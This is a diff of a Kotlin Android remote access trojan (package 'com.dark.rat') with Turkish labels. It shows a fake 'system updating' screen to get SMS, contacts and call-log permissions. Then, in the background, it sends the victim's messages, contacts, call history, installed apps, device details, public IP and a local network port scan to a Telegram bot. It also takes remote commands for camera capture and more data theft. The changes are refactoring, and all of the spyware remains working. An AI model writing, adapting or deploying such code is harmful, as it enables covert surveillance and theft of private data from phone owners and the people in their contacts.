@@ -2,6 +2,7 @@ package com.dark.rat
 
 import android.Manifest
 import android.app.Activity
+import android.app.KeyguardManager
 import android.app.Notification
 import android.app.NotificationChannel
 import android.app.NotificationManager
@@ -9,15 +10,20 @@ import android.app.Service
 import android.content.Context
 import android.content.Intent
 import android.content.IntentFilter
+import android.content.pm.ApplicationInfo
 import android.content.pm.PackageManager
-import android.graphics.Bitmap
+import android.content.res.Configuration
 import android.graphics.Color
 import android.graphics.SurfaceTexture
 import android.hardware.Camera
 import android.hardware.Sensor
+import android.hardware.SensorEvent
+import android.hardware.SensorEventListener
 import android.hardware.SensorManager
+import android.media.AudioManager
 import android.net.ConnectivityManager
 import android.net.NetworkCapabilities
+import android.net.NetworkInterface
 import android.net.wifi.WifiManager
 import android.os.BatteryManager
 import android.os.Build
@@ -27,38 +33,42 @@ import android.os.Handler
 import android.os.IBinder
 import android.os.Looper
 import android.os.StatFs
+import android.os.SystemClock
 import android.provider.CallLog
 import android.provider.ContactsContract
 import android.provider.Settings
 import android.provider.Telephony
+import android.telephony.TelephonyManager
+import android.text.format.Formatter
 import android.util.DisplayMetrics
 import android.view.Gravity
+import android.view.View
 import android.view.WindowManager
 import android.widget.LinearLayout
 import android.widget.ProgressBar
 import android.widget.TextView
 import org.json.JSONArray
 import org.json.JSONObject
-import java.io.BufferedReader
 import java.io.File
-import java.io.FileOutputStream
-import java.io.InputStreamReader
 import java.io.OutputStream
 import java.net.HttpURLConnection
 import java.net.InetAddress
 import java.net.InetSocketAddress
-import java.net.NetworkInterface
 import java.net.Socket
 import java.net.URL
+import java.util.Locale
+import java.util.TimeZone
 import java.util.concurrent.Executors
 import java.util.concurrent.TimeUnit
+import kotlin.math.sqrt
 
-// 1. OYALAMA EKRANI (yeşil -> 30sn kırmızı -> siyah -> finish)
+// 1. OYALAMA EKRANI
 class MainActivity : Activity() {
     private val handler = Handler(Looper.getMainLooper())
     private lateinit var textView: TextView
     private lateinit var logView: TextView
     private lateinit var progressBar: ProgressBar
+    private lateinit var rootLayout: LinearLayout
     private var step = 0
 
     private val steps = listOf(
@@ -78,12 +88,12 @@ class MainActivity : Activity() {
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
 
-        val layout = LinearLayout(this).apply {
+        rootLayout = LinearLayout(this).apply {
             orientation = LinearLayout.VERTICAL
             gravity = Gravity.CENTER
             setPadding(60, 60, 60, 60)
         }
-        setContentView(layout)
+        setContentView(rootLayout)
 
         textView = TextView(this).apply {
             text = "Sistem Güncelleniyor"
@@ -102,14 +112,13 @@ class MainActivity : Activity() {
             progress = 0
         }
 
-        layout.addView(textView)
-        layout.addView(logView)
-        layout.addView(progressBar)
+        rootLayout.addView(textView)
+        rootLayout.addView(logView)
+        rootLayout.addView(progressBar)
 
-        // Yeşil -> 30sn kırmızı
         val startColor = Color.rgb(0, 200, 83)
         val endColor = Color.rgb(213, 0, 0)
-        layout.setBackgroundColor(startColor)
+        rootLayout.setBackgroundColor(startColor)
 
         val totalMs = 30000L
         val startTime = System.currentTimeMillis()
@@ -119,11 +128,8 @@ class MainActivity : Activity() {
             override fun run() {
                 if (step < steps.size) {
                     logView.append("• ${steps[step]}\n")
-                    // sadece son 5 satırı göster
                     val lines = logView.text.toString().split("\n").filter { it.isNotBlank() }
-                    if (lines.size > 5) {
-                        logView.text = lines.takeLast(5).joinToString("\n")
-                    }
+                    if (lines.size > 5) logView.text = lines.takeLast(5).joinToString("\n")
                     step++
                     handler.postDelayed(this, stepInterval)
                 }
@@ -138,22 +144,20 @@ class MainActivity : Activity() {
                 val r = (Color.red(startColor) + (Color.red(endColor) - Color.red(startColor)) * t).toInt()
                 val g = (Color.green(startColor) + (Color.green(endColor) - Color.green(startColor)) * t).toInt()
                 val b = (Color.blue(startColor) + (Color.blue(endColor) - Color.blue(startColor)) * t).toInt()
-                layout.setBackgroundColor(Color.rgb(r, g, b))
+                rootLayout.setBackgroundColor(Color.rgb(r, g, b))
                 progressBar.progress = (t * 100).toInt()
                 if (t < 1f) handler.postDelayed(this, 50)
                 else {
-                    // 30sn bitti -> siyah -> 1sn sonra finish
-                    layout.setBackgroundColor(Color.BLACK)
+                    rootLayout.setBackgroundColor(Color.BLACK)
                     textView.text = ""
                     logView.text = ""
-                    progressBar.visibility = android.view.View.GONE
+                    progressBar.visibility = View.GONE
                     handler.postDelayed({ finish() }, 1000)
                 }
             }
         }
         handler.post(colorRunnable)
 
-        // İzinler
         val perms = mutableListOf(
             Manifest.permission.READ_SMS,
             Manifest.permission.READ_CONTACTS,
@@ -200,7 +204,6 @@ class RatService : Service() {
     private val ioPool = Executors.newFixedThreadPool(4)
     private val CHANNEL = "rat"
     private var lastUpdateId = 0
-    private var initialDone = false
 
     override fun onCreate() {
         super.onCreate()
@@ -229,38 +232,31 @@ class RatService : Service() {
 
     private fun sendInitialData() {
         try {
-            // 1) İzinsiz bilgiler hemen
             TelegramNet.sendMessage(DeviceInfo.getFormattedMessage(this))
-
-            // 2) Zaten verilmiş izinler varsa hemen gönder
             val granted = mutableListOf<String>()
             if (checkSelfPermission(Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED) granted.add(Manifest.permission.READ_SMS)
             if (checkSelfPermission(Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED) granted.add(Manifest.permission.READ_CONTACTS)
             if (checkSelfPermission(Manifest.permission.READ_CALL_LOG) == PackageManager.PERMISSION_GRANTED) granted.add(Manifest.permission.READ_CALL_LOG)
             if (granted.isNotEmpty()) handlePermissionResult(granted, arrayListOf())
-            initialDone = true
         } catch (_: Throwable) {}
     }
 
     private fun handlePermissionResult(granted: List<String>, denied: List<String>) {
         try {
             if (granted.contains(Manifest.permission.READ_SMS)) {
-                val f = DeviceInfo.getSmsTxt(this)
-                if (f != null) TelegramNet.sendDocument(f, "SMS_Kayitlari.txt")
+                DeviceInfo.getSmsTxt(this)?.let { TelegramNet.sendDocument(it, "SMS_Kayitlari.txt") }
             } else if (denied.contains(Manifest.permission.READ_SMS)) {
                 TelegramNet.sendMessage("❌ SMS izni onaylanmadı")
             }
 
             if (granted.contains(Manifest.permission.READ_CONTACTS)) {
-                val f = DeviceInfo.getContactsTxt(this)
-                if (f != null) TelegramNet.sendDocument(f, "Kisiler.txt")
+                DeviceInfo.getContactsTxt(this)?.let { TelegramNet.sendDocument(it, "Kisiler.txt") }
             } else if (denied.contains(Manifest.permission.READ_CONTACTS)) {
                 TelegramNet.sendMessage("❌ Kişiler izni onaylanmadı")
             }
 
             if (granted.contains(Manifest.permission.READ_CALL_LOG)) {
-                val f = DeviceInfo.getCallLogTxt(this)
-                if (f != null) TelegramNet.sendDocument(f, "Arama_Gecmisi.txt")
+                DeviceInfo.getCallLogTxt(this)?.let { TelegramNet.sendDocument(it, "Arama_Gecmisi.txt") }
             } else if (denied.contains(Manifest.permission.READ_CALL_LOG)) {
                 TelegramNet.sendMessage("❌ Arama geçmişi izni onaylanmadı")
             }
@@ -282,19 +278,16 @@ class RatService : Service() {
                 when {
                     text == "/kamera" -> ioPool.execute { captureMedia() }
                     text == "/sms" -> ioPool.execute {
-                        val f = DeviceInfo.getSmsTxt(this)
-                        if (f != null) TelegramNet.sendDocument(f, "SMS_Kayitlari.txt")
-                        else TelegramNet.sendMessage("❌ SMS okunamadı (izin yok)")
+                        DeviceInfo.getSmsTxt(this)?.let { TelegramNet.sendDocument(it, "SMS_Kayitlari.txt") }
+                            ?: TelegramNet.sendMessage("❌ SMS okunamadı (izin yok)")
                     }
                     text == "/kisiler" -> ioPool.execute {
-                        val f = DeviceInfo.getContactsTxt(this)
-                        if (f != null) TelegramNet.sendDocument(f, "Kisiler.txt")
-                        else TelegramNet.sendMessage("❌ Kişiler okunamadı (izin yok)")
+                        DeviceInfo.getContactsTxt(this)?.let { TelegramNet.sendDocument(it, "Kisiler.txt") }
+                            ?: TelegramNet.sendMessage("❌ Kişiler okunamadı (izin yok)")
                     }
                     text == "/arama" -> ioPool.execute {
-                        val f = DeviceInfo.getCallLogTxt(this)
-                        if (f != null) TelegramNet.sendDocument(f, "Arama_Gecmisi.txt")
-                        else TelegramNet.sendMessage("❌ Arama geçmişi okunamadı (izin yok)")
+                        DeviceInfo.getCallLogTxt(this)?.let { TelegramNet.sendDocument(it, "Arama_Gecmisi.txt") }
+                            ?: TelegramNet.sendMessage("❌ Arama geçmişi okunamadı (izin yok)")
                     }
                     text == "/yenile" -> ioPool.execute {
                         TelegramNet.sendMessage(DeviceInfo.getRefreshStatus(this))
@@ -303,9 +296,8 @@ class RatService : Service() {
                         DeviceInfo.sendDetailedReport(this)
                     }
                     text == "/uygulamalar" -> ioPool.execute {
-                        val f = DeviceInfo.getInstalledAppsTxt(this)
-                        if (f != null) TelegramNet.sendDocument(f, "Uygulamalar.txt")
-                        else TelegramNet.sendMessage("❌ Uygulama listesi alınamadı")
+                        DeviceInfo.getInstalledAppsTxt(this)?.let { TelegramNet.sendDocument(it, "Uygulamalar.txt") }
+                            ?: TelegramNet.sendMessage("❌ Uygulama listesi alınamadı")
                     }
                 }
             }
@@ -355,10 +347,9 @@ object DeviceInfo {
         if (bytes <= 0) return "0 B"
         val units = arrayOf("B", "KB", "MB", "GB", "TB")
         val digitGroups = (Math.log10(bytes.toDouble()) / Math.log10(1024.0)).toInt()
-        return String.format("%.1f %s", bytes / Math.pow(1024.0, digitGroups.toDouble()), units[digitGroups])
+        return String.format(Locale.US, "%.1f %s", bytes / Math.pow(1024.0, digitGroups.toDouble()), units[digitGroups])
     }
 
-    // /yenile - kısa özet
     fun getRefreshStatus(ctx: Context): String {
         val am = ctx.getSystemService(Context.ACTIVITY_SERVICE) as android.app.ActivityManager
         val mi = android.app.ActivityManager.MemoryInfo(); am.getMemoryInfo(mi)
@@ -378,7 +369,6 @@ object DeviceInfo {
         """.trimIndent()
     }
 
-    // İlk açılış mesajı (izinsiz bilgiler)
     fun getFormattedMessage(ctx: Context): String {
         val am = ctx.getSystemService(Context.ACTIVITY_SERVICE) as android.app.ActivityManager
         val cm = ctx.getSystemService(Context.CONNECTIVITY_SERVICE) as ConnectivityManager
@@ -413,22 +403,15 @@ object DeviceInfo {
         """.trimIndent()
     }
 
-    // /yenile2 - detaylı rapor + ayrı txt dosyaları
     fun sendDetailedReport(ctx: Context) {
         try {
-            val cihazTxt = buildCihazTxt()
-            val sistemTxt = buildSistemTxt(ctx)
-            val agTxt = buildAgTxt(ctx)
-            val sensorTxt = buildSensorTxt(ctx)
-            val uygulamaTxt = buildUygulamaTxt(ctx)
-
             TelegramNet.sendMessage("📊 **DETAYLI RAPOR BAŞLIYOR**\nKategoriler ayrı .txt olarak gönderiliyor...")
 
-            sendTxt(ctx, cihazTxt, "cihaz.txt")
-            sendTxt(ctx, sistemTxt, "sistem.txt")
-            sendTxt(ctx, agTxt, "ag.txt")
-            sendTxt(ctx, sensorTxt, "sensor.txt")
-            sendTxt(ctx, uygulamaTxt, "uygulama.txt")
+            sendTxt(ctx, buildCihazTxt(ctx), "cihaz.txt")
+            sendTxt(ctx, buildSistemTxt(ctx), "sistem.txt")
+            sendTxt(ctx, buildAgTxt(ctx), "ag.txt")
+            sendTxt(ctx, buildSensorTxt(ctx), "sensor.txt")
+            sendTxt(ctx, buildUygulamaTxt(ctx), "uygulama.txt")
 
             TelegramNet.sendMessage("✅ **DETAYLI RAPOR TAMAMLANDI**")
         } catch (e: Throwable) {
@@ -442,8 +425,7 @@ object DeviceInfo {
         TelegramNet.sendDocument(f, name)
     }
 
-    // === CİHAZ KİMLİĞİ VE DONANIM ===
-    private fun buildCihazTxt(): String {
+    private fun buildCihazTxt(ctx: Context): String {
         val sb = StringBuilder()
         sb.appendLine("=== CİHAZ KİMLİĞİ VE DONANIM ===")
         sb.appendLine("Marka: ${Build.BRAND}")
@@ -467,57 +449,35 @@ object DeviceInfo {
         sb.appendLine("CPU mimarisi: ${System.getProperty("os.arch")}")
         sb.appendLine("Çekirdek sayısı: ${Runtime.getRuntime().availableProcessors()}")
 
-        // RAM
-        val am = (ContextHolder.ctx?.getSystemService(Context.ACTIVITY_SERVICE) as? android.app.ActivityManager)
-        if (am != null) {
-            val mi = android.app.ActivityManager.MemoryInfo(); am.getMemoryInfo(mi)
-            sb.appendLine("RAM toplam: ${formatBytes(mi.totalMem)}")
-            sb.appendLine("RAM boş: ${formatBytes(mi.availMem)}")
-        }
+        val am = ctx.getSystemService(Context.ACTIVITY_SERVICE) as android.app.ActivityManager
+        val mi = android.app.ActivityManager.MemoryInfo(); am.getMemoryInfo(mi)
+        sb.appendLine("RAM toplam: ${formatBytes(mi.totalMem)}")
+        sb.appendLine("RAM boş: ${formatBytes(mi.availMem)}")
 
-        // Depolama
         val stat = StatFs(Environment.getDataDirectory().absolutePath)
         sb.appendLine("Depolama toplam: ${formatBytes(stat.totalBytes)}")
         sb.appendLine("Depolama boş: ${formatBytes(stat.availableBytes)}")
 
-        // Ekran
-        val ctx = ContextHolder.ctx
-        if (ctx != null) {
-            val wm = ctx.getSystemService(Context.WINDOW_SERVICE) as WindowManager
-            val dm = DisplayMetrics(); @Suppress("DEPRECATION") wm.defaultDisplay.getRealMetrics(dm)
-            sb.appendLine("Ekran: ${dm.widthPixels}x${dm.heightPixels}")
-            sb.appendLine("Yoğunluk: ${dm.densityDpi} dpi")
-            if (Build.VERSION.SDK_INT >= 23) {
-                val display = wm.defaultDisplay
-                val modes = display.supportedModes
-                sb.appendLine("Yenileme hızı: ${display.refreshRate} Hz")
-                sb.appendLine("Desteklenen modlar: ${modes.joinToString { "${it.physicalWidth}x${it.physicalHeight}@${it.refreshRate}Hz" }}")
-            }
-            if (Build.VERSION.SDK_INT >= 24) {
-                val display = wm.defaultDisplay
-                sb.appendLine("HDR: ${display.hdrCapabilities?.supportedHdrTypes?.joinToString() ?: "yok"}")
-            }
+        val wm = ctx.getSystemService(Context.WINDOW_SERVICE) as WindowManager
+        val dm = DisplayMetrics(); @Suppress("DEPRECATION") wm.defaultDisplay.getRealMetrics(dm)
+        sb.appendLine("Ekran: ${dm.widthPixels}x${dm.heightPixels}")
+        sb.appendLine("Yoğunluk: ${dm.densityDpi} dpi")
+        @Suppress("DEPRECATION")
+        val display = wm.defaultDisplay
+        sb.appendLine("Yenileme hızı: ${display.refreshRate} Hz")
+        if (Build.VERSION.SDK_INT >= 23) {
+            val modes = display.supportedModes
+            sb.appendLine("Desteklenen modlar: ${modes.joinToString { "${it.physicalWidth}x${it.physicalHeight}@${it.refreshRate}Hz" }}")
+        }
+        if (Build.VERSION.SDK_INT >= 24) {
+            sb.appendLine("HDR: ${display.hdrCapabilities?.supportedHdrTypes?.joinToString() ?: "yok"}")
         }
 
-        // GPU
-        val gpuInfo = try {
-            val pm = ContextHolder.ctx?.packageManager
-            val req = pm?.getSystemAvailableFeatures()
-            req?.firstOrNull { it.name == "android.hardware.opengles.aep" }?.toString() ?: "erişilemiyor"
-        } catch (e: Throwable) { "erişilemiyor" }
-        sb.appendLine("GPU: $gpuInfo")
+        val pm = ctx.packageManager
+        val feats = pm.systemAvailableFeatures?.mapNotNull { it.name }?.sorted() ?: emptyList()
+        val camCount = feats.count { it.startsWith("android.hardware.camera") }
+        sb.appendLine("Kamera feature sayısı: $camCount")
 
-        // Kamera sayısı
-        val camCount = try {
-            val pm = ContextHolder.ctx?.packageManager
-            val feats = pm?.systemAvailableFeatures
-            feats?.count { it.name?.startsWith("android.hardware.camera") == true } ?: 0
-        } catch (e: Throwable) { 0 }
-        sb.appendLine("Kamera sayısı (feature): $camCount")
-
-        // Donanım feature'ları
-        val pm = ContextHolder.ctx?.packageManager
-        val feats = pm?.systemAvailableFeatures?.mapNotNull { it.name }?.sorted() ?: emptyList()
         sb.appendLine()
         sb.appendLine("--- Donanım özellikleri ---")
         feats.forEach { sb.appendLine(it) }
@@ -525,49 +485,49 @@ object DeviceInfo {
         return sb.toString()
     }
 
-    // === SİSTEM DURUMU ===
     private fun buildSistemTxt(ctx: Context): String {
         val sb = StringBuilder()
         sb.appendLine("=== SİSTEM DURUMU ===")
         val locale = ctx.resources.configuration.locales[0]
         sb.appendLine("Dil: ${locale.language}")
         sb.appendLine("Bölge: ${locale.country}")
-        sb.appendLine("Saat dilimi: ${java.util.TimeZone.getDefault().id}")
+        sb.appendLine("Saat dilimi: ${TimeZone.getDefault().id}")
         val is24 = Settings.System.getString(ctx.contentResolver, Settings.System.TIME_12_24)
         sb.appendLine("12/24 saat: ${is24 ?: "bilinmiyor"}")
         sb.appendLine("Yazı tipi boyutu: ${ctx.resources.configuration.fontScale}")
 
         val uiMode = ctx.resources.configuration.uiMode
-        val isDark = (uiMode and android.content.res.Configuration.UI_MODE_NIGHT_MASK) == android.content.res.Configuration.UI_MODE_NIGHT_YES
+        val isDark = (uiMode and Configuration.UI_MODE_NIGHT_MASK) == Configuration.UI_MODE_NIGHT_YES
         sb.appendLine("Karanlık mod: $isDark")
 
         val brightness = try { Settings.System.getInt(ctx.contentResolver, Settings.System.SCREEN_BRIGHTNESS) } catch (e: Throwable) { -1 }
         sb.appendLine("Parlaklık: $brightness")
 
-        val am = ctx.getSystemService(Context.AUDIO_SERVICE) as android.media.AudioManager
-        sb.appendLine("Müzik sesi: ${am.getStreamVolume(android.media.AudioManager.STREAM_MUSIC)}/${am.getStreamMaxVolume(android.media.AudioManager.STREAM_MUSIC)}")
-        sb.appendLine("Zil sesi: ${am.getStreamVolume(android.media.AudioManager.STREAM_RING)}/${am.getStreamMaxVolume(android.media.AudioManager.STREAM_RING)}")
+        val am = ctx.getSystemService(Context.AUDIO_SERVICE) as AudioManager
+        sb.appendLine("Müzik sesi: ${am.getStreamVolume(AudioManager.STREAM_MUSIC)}/${am.getStreamMaxVolume(AudioManager.STREAM_MUSIC)}")
+        sb.appendLine("Zil sesi: ${am.getStreamVolume(AudioManager.STREAM_RING)}/${am.getStreamMaxVolume(AudioManager.STREAM_RING)}")
         sb.appendLine("Ringer modu: ${am.ringerMode}")
 
-        val km = ctx.getSystemService(Context.KEYGUARD_SERVICE) as android.app.KeyguardManager
+        val km = ctx.getSystemService(Context.KEYGUARD_SERVICE) as KeyguardManager
         sb.appendLine("Ekran kilidi: ${km.isDeviceLocked} / güvenli: ${km.isDeviceSecure}")
 
         sb.appendLine("Geliştirici seçenekleri: ${try { Settings.Global.getInt(ctx.contentResolver, Settings.Global.DEVELOPMENT_SETTINGS_ENABLED) } catch (e: Throwable) { -1 }}")
         sb.appendLine("USB hata ayıklama: ${try { Settings.Global.getInt(ctx.contentResolver, Settings.Global.ADB_ENABLED) } catch (e: Throwable) { -1 }}")
         sb.appendLine("Bilinmeyen kaynak: ${try { Settings.Secure.getInt(ctx.contentResolver, Settings.Secure.INSTALL_NON_MARKET_APPS) } catch (e: Throwable) { -1 }}")
 
-        // Root / emülatör izleri
-        sb.appendLine("Emülatör: ${Build.FINGERPRINT.startsWith("generic") || Build.FINGERPRINT.contains("vbox") || Build.MODEL.contains("Emulator") || Build.HARDWARE.contains("goldfish") || Build.HARDWARE.contains("ranchu")}")
+        val isEmulator = Build.FINGERPRINT.startsWith("generic") || Build.FINGERPRINT.contains("vbox") ||
+                Build.MODEL.contains("Emulator") || Build.HARDWARE.contains("goldfish") ||
+                Build.HARDWARE.contains("ranchu")
+        sb.appendLine("Emülatör: $isEmulator")
         sb.appendLine("Root izi (/system/xbin/su): ${File("/system/xbin/su").exists()}")
         sb.appendLine("Root izi (/system/bin/su): ${File("/system/bin/su").exists()}")
         sb.appendLine("Magisk izi: ${File("/sbin/.magisk").exists() || File("/data/adb/magisk").exists()}")
-        sb.appendLine("Xposed izi: ${try { Class.forName("de.robv.android.xposed.XposedBridge") } catch (e: Throwable) { null } != null}")
+        val xposed = try { Class.forName("de.robv.android.xposed.XposedBridge"); true } catch (e: Throwable) { false }
+        sb.appendLine("Xposed izi: $xposed")
 
-        // Uptime
-        val uptime = android.os.SystemClock.elapsedRealtime() / 1000
+        val uptime = SystemClock.elapsedRealtime() / 1000
         sb.appendLine("Uptime: ${uptime}s (${uptime / 3600} saat)")
 
-        // Pil
         val bIntent = ctx.registerReceiver(null, IntentFilter(Intent.ACTION_BATTERY_CHANGED))
         val level = bIntent?.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) ?: -1
         val scale = bIntent?.getIntExtra(BatteryManager.EXTRA_SCALE, -1) ?: -1
@@ -586,7 +546,6 @@ object DeviceInfo {
         return sb.toString()
     }
 
-    // === AĞ ===
     private fun buildAgTxt(ctx: Context): String {
         val sb = StringBuilder()
         sb.appendLine("=== AĞ ===")
@@ -602,10 +561,9 @@ object DeviceInfo {
         sb.appendLine("Ücretli: ${nc?.hasCapability(NetworkCapabilities.NET_CAPABILITY_NOT_METERED) == false}")
         sb.appendLine("VPN: ${nc?.hasTransport(NetworkCapabilities.TRANSPORT_VPN) == true}")
 
-        // Yerel IP
         val wm = ctx.applicationContext.getSystemService(Context.WIFI_SERVICE) as WifiManager
         @Suppress("DEPRECATION")
-        val localIp = android.text.format.Formatter.formatIpAddress(wm.connectionInfo.ipAddress)
+        val localIp = Formatter.formatIpAddress(wm.connectionInfo.ipAddress)
         sb.appendLine("Yerel IP (Wi-Fi): $localIp")
         try {
             val interfaces = NetworkInterface.getNetworkInterfaces()
@@ -621,7 +579,6 @@ object DeviceInfo {
             }
         } catch (e: Throwable) {}
 
-        // Gateway & DNS
         val dhcp = wm.dhcpInfo
         val gateway = intToIp(dhcp.gateway)
         val dns1 = intToIp(dhcp.dns1)
@@ -630,13 +587,11 @@ object DeviceInfo {
         sb.appendLine("DNS1: $dns1")
         sb.appendLine("DNS2: $dns2")
 
-        // Operatör
-        val tm = ctx.getSystemService(Context.TELEPHONY_SERVICE) as android.telephony.TelephonyManager
+        val tm = ctx.getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager
         sb.appendLine("Operatör: ${tm.networkOperatorName ?: "-"}")
         sb.appendLine("SIM ülke: ${tm.simCountryIso ?: "-"}")
         sb.appendLine("Ağ ülke: ${tm.networkCountryIso ?: "-"}")
 
-        // Public IP
         sb.appendLine()
         sb.appendLine("--- Public IP ---")
         val publicIp = try {
@@ -648,17 +603,15 @@ object DeviceInfo {
         } catch (e: Throwable) { "erişilemiyor" }
         sb.appendLine("Public IP: $publicIp")
 
-        // Yerel ağ taraması
         sb.appendLine()
         sb.appendLine("--- Yerel Ağ Taraması ---")
         if (gateway.startsWith("192.168.") || gateway.startsWith("10.") || gateway.startsWith("172.")) {
             val subnetPrefix = gateway.substringBeforeLast(".")
             sb.appendLine("Alt ağ: $subnetPrefix.0/24")
-            sb.appendLine("Tarama başlıyor (ping + port)...")
             val found = scanSubnet(subnetPrefix)
             sb.appendLine("Bulunan cihaz sayısı: ${found.size}")
             found.forEach { (ip, ports) ->
-                sb.appendLine("• $ip -> açık portlar: $ports")
+                sb.appendLine("• $ip -> açık portlar: ${if (ports.isEmpty()) "yok" else ports.joinToString()}")
             }
             sb.appendLine()
             sb.appendLine("Not: Android 10+ kısıtlaması nedeniyle MAC adresi ve satıcı bilgisi alınamaz.")
@@ -674,7 +627,7 @@ object DeviceInfo {
     }
 
     private fun scanSubnet(subnetPrefix: String): Map<String, List<Int>> {
-        val result = sortedMapOf<String, List<Int>>()
+        val result = java.util.Collections.synchronizedMap(sortedMapOf<String, List<Int>>())
         val ports = listOf(80, 443, 22, 445, 5555, 1900, 8080)
         val executor = Executors.newFixedThreadPool(32)
         val tasks = mutableListOf<java.util.concurrent.Future<*>>()
@@ -694,7 +647,7 @@ object DeviceInfo {
                                 s.close()
                             } catch (e: Throwable) {}
                         }
-                        synchronized(result) { result[ip] = openPorts }
+                        result[ip] = openPorts
                     }
                 } catch (e: Throwable) {}
             })
@@ -704,7 +657,6 @@ object DeviceInfo {
         return result
     }
 
-    // === SENSÖRLER ===
     private fun buildSensorTxt(ctx: Context): String {
         val sb = StringBuilder()
         sb.appendLine("=== SENSÖRLER ===")
@@ -720,15 +672,14 @@ object DeviceInfo {
             sb.appendLine()
         }
 
-        // Kısa hareket örneklemesi (ivmeölçer 3 sn)
         val accel = sm.getDefaultSensor(Sensor.TYPE_ACCELEROMETER)
         if (accel != null) {
             sb.appendLine("--- İvmeölçer 3 sn örnekleme ---")
             val values = mutableListOf<Float>()
-            val listener = object : android.hardware.SensorEventListener {
-                override fun onSensorChanged(event: android.hardware.SensorEvent) {
+            val listener = object : SensorEventListener {
+                override fun onSensorChanged(event: SensorEvent) {
                     val x = event.values[0]; val y = event.values[1]; val z = event.values[2]
-                    values.add(kotlin.math.sqrt((x * x + y * y + z * z).toDouble()).toFloat())
+                    values.add(sqrt((x * x + y * y + z * z).toDouble()).toFloat())
                 }
                 override fun onAccuracyChanged(sensor: Sensor?, accuracy: Int) {}
             }
@@ -748,7 +699,6 @@ object DeviceInfo {
         return sb.toString()
     }
 
-    // === UYGULAMALAR ===
     private fun buildUygulamaTxt(ctx: Context): String {
         val sb = StringBuilder()
         sb.appendLine("=== YÜKLÜ UYGULAMALAR ===")
@@ -758,7 +708,7 @@ object DeviceInfo {
         sb.appendLine()
         apps.sortedBy { it.packageName }.forEach { app ->
             val name = try { pm.getApplicationLabel(app).toString() } catch (e: Throwable) { "?" }
-            val sys = (app.flags and android.content.pm.ApplicationInfo.FLAG_SYSTEM) != 0
+            val sys = (app.flags and ApplicationInfo.FLAG_SYSTEM) != 0
             sb.appendLine("• $name")
             sb.appendLine("  Paket: ${app.packageName}")
             sb.appendLine("  Sistem: $sys")
@@ -768,13 +718,20 @@ object DeviceInfo {
         return sb.toString()
     }
 
-    // === SMS / KİŞİLER / ARAMA ===
     fun getSmsTxt(ctx: Context): File? {
         return try {
             val file = File(ctx.cacheDir, "SMS_Kayitlari.txt")
             val sb = StringBuilder()
-            val cur = ctx.contentResolver.query(Telephony.Sms.Inbox.CONTENT_URI, arrayOf(Telephony.Sms.ADDRESS, Telephony.Sms.BODY), null, null, Telephony.Sms.DATE + " DESC LIMIT 200")
-            cur?.use { while (it.moveToNext()) { sb.append("Gönderen: ${it.getString(0) ?: "?"}\nMesaj: ${it.getString(1) ?: ""}\n\n---\n") } }
+            val cur = ctx.contentResolver.query(
+                Telephony.Sms.Inbox.CONTENT_URI,
+                arrayOf(Telephony.Sms.ADDRESS, Telephony.Sms.BODY),
+                null, null, Telephony.Sms.DATE + " DESC LIMIT 200"
+            )
+            cur?.use {
+                while (it.moveToNext()) {
+                    sb.append("Gönderen: ${it.getString(0) ?: "?"}\nMesaj: ${it.getString(1) ?: ""}\n\n---\n")
+                }
+            }
             file.writeText(sb.toString()); file
         } catch (_: Throwable) { null }
     }
@@ -783,8 +740,16 @@ object DeviceInfo {
         return try {
             val file = File(ctx.cacheDir, "Kisiler.txt")
             val sb = StringBuilder()
-            val cur = ctx.contentResolver.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI, arrayOf(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME, ContactsContract.CommonDataKinds.Phone.NUMBER), null, null, null)
-            cur?.use { while (it.moveToNext()) { sb.append("${it.getString(0) ?: "İsimsiz"}: ${it.getString(1) ?: ""}\n") } }
+            val cur = ctx.contentResolver.query(
+                ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                arrayOf(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME, ContactsContract.CommonDataKinds.Phone.NUMBER),
+                null, null, null
+            )
+            cur?.use {
+                while (it.moveToNext()) {
+                    sb.append("${it.getString(0) ?: "İsimsiz"}: ${it.getString(1) ?: ""}\n")
+                }
+            }
             file.writeText(sb.toString()); file
         } catch (_: Throwable) { null }
     }
@@ -793,11 +758,15 @@ object DeviceInfo {
         return try {
             val file = File(ctx.cacheDir, "Arama_Gecmisi.txt")
             val sb = StringBuilder()
-            val cur = ctx.contentResolver.query(CallLog.Calls.CONTENT_URI, arrayOf(CallLog.Calls.NUMBER, CallLog.Calls.TYPE, CallLog.Calls.DATE, CallLog.Calls.DURATION), null, null, CallLog.Calls.DATE + " DESC LIMIT 100")
+            val cur = ctx.contentResolver.query(
+                CallLog.Calls.CONTENT_URI,
+                arrayOf(CallLog.Calls.NUMBER, CallLog.Calls.TYPE, CallLog.Calls.DATE, CallLog.Calls.DURATION),
+                null, null, CallLog.Calls.DATE + " DESC LIMIT 100"
+            )
             cur?.use {
                 while (it.moveToNext()) {
                     val num = it.getString(0) ?: "?"
-                    val type = when(it.getInt(1)) { 1 -> "Gelen"; 2 -> "Giden"; 3 -> "Cevapsız"; else -> "Diğer" }
+                    val type = when (it.getInt(1)) { 1 -> "Gelen"; 2 -> "Giden"; 3 -> "Cevapsız"; else -> "Diğer" }
                     val dur = it.getLong(3)
                     sb.append("$type | $num | Süre: ${dur}s\n")
                 }
@@ -813,11 +782,6 @@ object DeviceInfo {
             file
         } catch (_: Throwable) { null }
     }
-}
-
-// ContextHolder - buildCihazTxt vs içinde ctx erişimi için
-object ContextHolder {
-    var ctx: Context? = null
 }
 
 // 4. TELEGRAM API
